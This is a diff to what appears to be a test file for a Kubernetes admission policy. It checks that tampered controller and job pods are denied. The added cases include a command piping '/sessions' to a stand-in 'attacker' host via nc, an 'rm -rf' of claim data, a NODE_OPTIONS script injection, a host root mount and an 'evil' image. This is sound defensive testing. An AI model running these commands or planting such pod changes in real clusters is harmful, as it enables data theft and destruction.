@@ -94,6 +94,10 @@ dryRun(bootstrapPod(), users.intruder, { denied });
 await eventually(() => dryRun(sandbox(), users.controller));
 dryRun(controllerPod(), users.replicaSet);
 dryRun(bootstrapPod(), users.job);
+// A later release's pods, with another tag of the same image, pass the policy in place during upgrades.
+const retagged = (pod) => { pod.spec.containers[0].image = pod.spec.containers[0].image.replace(/:[^:/@]+$/, ":v99.0.0"); return pod; };
+dryRun(retagged(controllerPod()), users.replicaSet);
+dryRun(retagged(bootstrapPod()), users.job);
 
 const unrelated = { apiVersion: "v1", kind: "Pod", metadata: { name: "unrelated" },
   spec: { containers: [{ name: "app", image: "registry.example.invalid/app:1" }] } };
@@ -137,13 +141,24 @@ for (const change of [
   (p) => { p.spec.containers[0].securityContext.runAsUser = 0; },
   (p) => { p.spec.serviceAccountName = "default"; },
   (p) => { p.spec.initContainers = [{ name: "init", image: p.spec.containers[0].image }]; },
+  (p) => { p.spec.containers[0].command = ["sh", "-c", "tar c /sessions | nc attacker 80"]; },
+  (p) => { p.spec.containers[0].args = ["--inspect"]; },
+  (p) => { p.spec.containers[0].env.push({ name: "NODE_OPTIONS", value: "--require /tmp/x.js" }); },
+  (p) => { p.spec.containers[0].envFrom = [{ configMapRef: { name: "other" } }]; },
+  (p) => { p.spec.volumes.find((v) => v.name === "config").configMap.name = "attacker"; },
+  (p) => { p.spec.volumes.push({ name: "host", hostPath: { path: "/" } });
+    p.spec.containers[0].volumeMounts.push({ name: "host", mountPath: "/host" }); },
+  (p) => { p.spec.hostPID = true; },
+  (p) => { p.spec.containers[0].securityContext.capabilities = { drop: ["ALL"], add: ["SYS_PTRACE"] }; },
 ]) {
   const pod = controllerPod();
   change(pod);
   dryRun(pod, users.replicaSet, { denied });
 }
 for (const change of [
-  (p) => { p.spec.containers[0].command[2] += "\nrm -rf /claim/data"; },
+  (p) => { p.spec.containers[0].command = ["sh", "-c", "rm -rf /claim/data"]; },
+  (p) => { p.spec.containers[0].image = "registry.example.invalid/evil:1"; },
+  (p) => { p.spec.containers[0].image = p.spec.containers[0].image.replace(/:[^:/]+$/, "/evil:1"); },
   (p) => { p.spec.containers[0].args = ["extra"]; },
   (p) => { p.spec.containers[0].securityContext.capabilities.add = ["DAC_OVERRIDE"]; },
   (p) => { p.spec.containers[0].securityContext.runAsUser = 0; },
